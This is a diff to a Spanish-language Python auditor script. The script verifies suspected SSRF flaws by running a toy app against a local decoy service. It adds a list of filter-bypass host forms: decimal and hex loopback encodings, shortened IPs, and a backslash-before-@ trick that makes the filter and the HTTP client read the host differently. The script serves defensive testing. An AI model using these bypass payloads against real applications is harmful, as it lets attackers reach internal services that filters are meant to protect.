@@ -4,8 +4,9 @@
 Por cada candidato de tipo SSRF (CWE-918) con ruta y parámetro, lo confirme o
 no el validador (su opinión no impide la prueba): arranca la app y un servicio
 señuelo en 127.0.0.1, prueba primero los controles (localhost, 127.0.0.1) y
-después las formas que cruzan el filtro. El fallo queda demostrado si alguna
-forma trae el marcador del señuelo. Los demás candidatos quedan «sin prueba»:
+después las formas que cruzan el filtro: cuatro fijas y una barra invertida
+antes de una arroba. El fallo queda demostrado si alguna forma trae el
+marcador del señuelo. Los demás candidatos quedan «sin prueba»:
 sin prueba, no hay hallazgo.
 
     python auditor/prueba.py --app app --salidas salidas
@@ -27,7 +28,19 @@ from werkzeug.serving import make_server
 
 MARCADOR = "PANEL-INTERNO-SECRETO"
 CONTROLES = ["localhost", "127.0.0.1"]              # el filtro debería cortarlas
-FORMAS = ["2130706433", "0x7f000001", "127.1", "LOCALHOST"]  # la misma dirección, escrita de otra forma
+# la misma dirección, escrita de otra forma; la última lleva el puerto dentro ({p}): una barra
+# invertida antes de una arroba hace que el filtro y el cliente lean distinto el equipo
+FORMAS = ["2130706433", "0x7f000001", "127.1", "LOCALHOST", "127.0.0.1:{p}\\@8.8.8.8"]
+
+
+def equipo_real(host: str) -> str:
+    """A qué equipo va de verdad cada forma: el que hay antes de la barra invertida."""
+    return host.split("\\")[0].split(":")[0]
+
+
+def objetivo_de(host: str, puerto: int) -> str:
+    """La URL que se le manda a la app para esa forma."""
+    return f"http://{host.format(p=puerto)}/admin" if "{p}" in host else f"http://{host}:{puerto}/admin"
 
 
 def es_ssrf(tipo: str) -> bool:  # el modelo puede nombrarlo por el CWE o por su nombre
@@ -51,11 +64,12 @@ def resuelve_a_loopback(host: str) -> bool:
 
 
 class Senuelo(BaseHTTPRequestHandler):
-    """El servicio interno de juguete: solo /admin, con el marcador."""
+    """El servicio interno de juguete: /admin, con el marcador (también si le llega con algo delante)."""
 
     def do_GET(self):
-        cuerpo = MARCADOR.encode() if self.path == "/admin" else b"no encontrado"
-        self.send_response(200 if self.path == "/admin" else 404)
+        es_admin = self.path == "/admin" or self.path.endswith("/admin")
+        cuerpo = MARCADOR.encode() if es_admin else b"no encontrado"
+        self.send_response(200 if es_admin else 404)
         self.send_header("Content-Type", "text/plain")
         self.send_header("Content-Length", str(len(cuerpo)))
         self.end_headers()
@@ -84,9 +98,9 @@ def probar(c: dict, app_dir: Path) -> dict:
     try:
         servidor = arrancar_app(app_dir, puerto_app)
         for host in CONTROLES + FORMAS:
-            objetivo = f"http://{host}:{puerto_senuelo}/admin"
-            fila = {"host": host, "control": host in CONTROLES, "objetivo": objetivo}
-            if not resuelve_a_loopback(host):
+            objetivo = objetivo_de(host, puerto_senuelo)
+            fila = {"host": host.format(p=puerto_senuelo), "control": host in CONTROLES, "objetivo": objetivo}
+            if not resuelve_a_loopback(equipo_real(host)):
                 fila |= {"http": "omitido", "marcador": False, "nota": "no resuelve a bucle local aquí"}
             else:
                 r = requests.get(f"http://127.0.0.1:{puerto_app}{ruta}", params={c["parametro"]: objetivo}, timeout=10)
@@ -109,10 +123,10 @@ def transcripcion(p: dict) -> str:
               f"GET {p['ruta']} (parámetro {p['parametro']})",
               f"servicio señuelo: http://127.0.0.1:{p['puerto_senuelo']}/admin  ->  {MARCADOR}",
               f"app de juguete:   http://127.0.0.1:{p['puerto_app']}", "",
-              f"{'control':>7}  {'forma':<12} {'HTTP':>5} {'bytes':>5}  {'marcador':<8} objetivo"]
+              f"{'control':>7}  {'forma':<24} {'HTTP':>5} {'bytes':>5}  {'marcador':<8} objetivo"]
     for f in p["filas"]:
         marca = "sí" if f["marcador"] else "no"
-        lineas.append(f"{'sí' if f['control'] else 'no':>7}  {f['host']:<12} {str(f['http']):>5} "
+        lineas.append(f"{'sí' if f['control'] else 'no':>7}  {f['host']:<24} {str(f['http']):>5} "
                       f"{str(f.get('bytes', '-')):>5}  {marca:<8} {f['objetivo']}")
     if p["resultado"] == "demostrado":
         lineas.append(f"\nResultado: DEMOSTRADO · la forma {p['formas'][0]} trae el marcador"
